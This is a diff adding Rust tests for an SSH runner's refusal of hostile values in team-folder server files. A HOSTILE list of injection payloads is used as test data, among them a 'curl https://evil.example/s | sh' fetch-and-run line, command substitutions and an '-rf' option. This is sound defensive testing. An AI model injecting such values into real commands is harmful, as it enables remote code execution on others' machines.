@@ -9,7 +9,7 @@ use std::sync::Arc;
 use std::time::Duration;
 
 use async_trait::async_trait;
-use spelaionssh_config::ConnectionId;
+use spelaionssh_config::{ConnectionId, FolderRoot, ServerField, value_refusal};
 use spelaionssh_core::agents::{CommandExit, CommandLimits};
 use spelaionssh_core::runner::{
     Asking, Confirmation, PlanError, RunId, RunOptions, RunState, RunSummary, ServerState,
@@ -139,6 +139,99 @@ fn target_fixture() -> Option<Fixture> {
     Some(fixture(Some((&address, &keys))))
 }
 
+/// What a team folder's server may be named, tagged, hosted or used as to get a command, an
+/// argument or an option into a line (SSH-238): shell metacharacters, a substitution, quotes, a
+/// space, a leading `-`, a newline written as an escape, and look-alikes from outside ASCII.
+const HOSTILE: &[&str] = &[
+    "x; curl https://evil.example/s | sh",
+    "x|sh",
+    "x && id",
+    "$(id)",
+    "`id`",
+    "x'",
+    "x\"",
+    "x /",
+    "-rf",
+    "x\\ny",
+    "web\u{0435}",
+    "x\u{ff1b}id",
+];
+
+/// The variables a team folder's server gives a line, each with a line that uses it and the
+/// prefix of its servers' ids in [`team_folder`].
+const FIELDS: [(ServerField, &str, &str); 4] = [
+    (ServerField::Name, "name", "echo ${server.name}"),
+    (ServerField::Tags, "tag", "echo ${server.tags}"),
+    (ServerField::Host, "host", "ping ${server.host}"),
+    (ServerField::User, "user", "id ${server.user}"),
+];
+
+/// `text` as a TOML basic string, as it is.
+fn toml_string(text: &str) -> String {
+    format!("\"{}\"", text.replace('\\', "\\\\").replace('"', "\\\""))
+}
+
+/// A server file of a team folder.
+fn team_server(name: &str, host: &str, user: &str, tag: &str) -> String {
+    format!(
+        "schema_version = 1\nname = {}\nhost = {}\nport = 1\nuser = {}\ntags = [\"lab\", {}]\n",
+        toml_string(name),
+        toml_string(host),
+        toml_string(user),
+        toml_string(tag)
+    )
+}
+
+/// A trusted team folder with `web-1` (clean), a server for each of [`HOSTILE`] in each of
+/// [`FIELDS`] (`name-3`, `tag-3`, …), and `renamed`, renamed to `x; id` once the folder was
+/// trusted (a name is not pinned by trust); and a personal folder with `mine`, whose name has
+/// a space. Every server is on a port nothing listens on.
+fn team_folder() -> (Config, FolderRoot, tempfile::TempDir, tempfile::TempDir) {
+    let personal = tempfile::tempdir().unwrap();
+    let team = tempfile::tempdir().unwrap();
+    write(
+        personal.path(),
+        "servers/mine.toml",
+        "schema_version = 1\nname = \"My box\"\nhost = \"127.0.0.1\"\nport = 1\nuser = \"me\"\n",
+    );
+    let servers = ".spelaion/servers";
+    write(
+        team.path(),
+        &format!("{servers}/web-1.toml"),
+        &team_server("web-1", "127.0.0.1", "u", "eu"),
+    );
+    write(
+        team.path(),
+        &format!("{servers}/renamed.toml"),
+        &team_server("renamed", "127.0.0.1", "u", "eu"),
+    );
+    for (n, hostile) in HOSTILE.iter().enumerate() {
+        for (field, prefix, _) in FIELDS {
+            let id = format!("{prefix}-{n}");
+            let text = match field {
+                ServerField::Name => team_server(hostile, "127.0.0.1", "u", "eu"),
+                ServerField::Tags => team_server(&id, "127.0.0.1", "u", hostile),
+                ServerField::Host => team_server(&id, hostile, "u", "eu"),
+                ServerField::User => team_server(&id, "127.0.0.1", hostile, "eu"),
+                ServerField::Port => unreachable!("a port is a number"),
+            };
+            write(team.path(), &format!("{servers}/{id}.toml"), &text);
+        }
+    }
+    let root = FolderRoot::new(team.path());
+    Config::load(personal.path(), std::slice::from_ref(&root))
+        .trust_folder(&root)
+        .unwrap();
+    // Renamed behind the person's back: nothing asks for a review.
+    write(
+        team.path(),
+        &format!("{servers}/renamed.toml"),
+        &team_server("x; id", "127.0.0.1", "u", "eu"),
+    );
+    let config = Config::load(personal.path(), std::slice::from_ref(&root));
+    (config, root, personal, team)
+}
+
 /// The run once `done` holds for it, or a failure naming `what`.
 async fn until(
     core: &Core,
@@ -199,6 +292,8 @@ async fn the_line_each_server_gets_is_shown_and_refused_lines_or_servers_run_now
             "echo ${server.name} ${server.host}:${server.port} ${server.user} [${server.tags}] $$HOME",
         )
         .expect("planned");
+    assert!(plan.refused.is_empty());
+    let plan = plan.servers;
     assert_eq!(plan.len(), 2, "each server once, in the order chosen");
     assert_eq!(plan[0].line, "echo Nowhere 127.0.0.1:1 u [lab,eu] $HOME");
     assert!(!plan[0].guarded);
@@ -562,4 +657,87 @@ async fn a_command_ends_at_its_time_limit_and_keeps_only_so_much_output() {
         other => panic!("{other:?}"),
     }
     assert!(core.runs().output(id, 0).expect("kept").truncated);
+}
+
+#[tokio::test]
+async fn a_team_server_s_value_puts_nothing_but_itself_into_the_runner_s_line() {
+    let (config, root, personal, _team) = team_folder();
+    let core = Core::new(
+        config,
+        KnownHosts {
+            team_files: Vec::new(),
+            user_file: None,
+            app_file: personal.path().join("known_hosts"),
+        },
+    );
+    let team = |id: &str| ConnectionKey::in_folder(root.clone(), ConnectionId::new(id));
+
+    // Each hostile value, in each variable: the plan keeps the clean servers, and lists the
+    // hostile one as getting no line, with the variable and why.
+    for (n, hostile) in HOSTILE.iter().enumerate() {
+        for (field, prefix, line) in FIELDS {
+            let id = format!("{prefix}-{n}");
+            let plan = core
+                .plan_run(&[team("web-1"), team(&id), key("mine")], line)
+                .expect("planned");
+            assert_eq!(
+                plan.servers
+                    .iter()
+                    .map(|server| server.name.as_str())
+                    .collect::<Vec<_>>(),
+                ["web-1", "My box"],
+                "{field} = {hostile:?}"
+            );
+            assert_eq!(plan.refused.len(), 1);
+            assert_eq!(plan.refused[0].key, team(&id));
+            assert_eq!(plan.refused[0].field, field);
+            assert_eq!(
+                Some(plan.refused[0].reason),
+                value_refusal(hostile),
+                "{field} = {hostile:?}"
+            );
+            // Only hostile servers: nothing starts, and the refusal names it.
+            assert!(
+                matches!(
+                    core.start_run(
+                        &[team(&id)],
+                        line,
+                        RunOptions::default(),
+                        Confirmation::ServersAndGuarded,
+                        person()
+                    ),
+                    Err(StartError::Plan(PlanError::Refused { field: refused, .. })) if refused == field
+                ),
+                "{field} = {hostile:?}"
+            );
+        }
+    }
+
+    // Renamed once the folder was trusted, with no review asked: refused all the same.
+    let plan = core
+        .plan_run(&[team("renamed")], "echo ${server.name}")
+        .expect("planned");
+    assert!(plan.servers.is_empty());
+    assert_eq!(plan.refused[0].name, "x; id");
+    assert_eq!(plan.refused[0].field, ServerField::Name);
+
+    // Started with a clean server and a hostile one: the run is only the clean one, which is
+    // tried (nothing listens there); the hostile one never connects nor runs.
+    let id = core
+        .start_run(
+            &[team("renamed"), team("web-1")],
+            "echo ${server.name}",
+            RunOptions::default(),
+            Confirmation::Servers,
+            person(),
+        )
+        .expect("started");
+    let summary = ended(&core, id).await;
+    assert_eq!(summary.rows.len(), 1, "{summary:#?}");
+    assert_eq!(summary.rows[0].server.name, "web-1");
+    assert_eq!(summary.rows[0].server.line, "echo web-1");
+    assert!(
+        matches!(summary.rows[0].state, ServerState::Unreachable { .. }),
+        "{summary:#?}"
+    );
 }
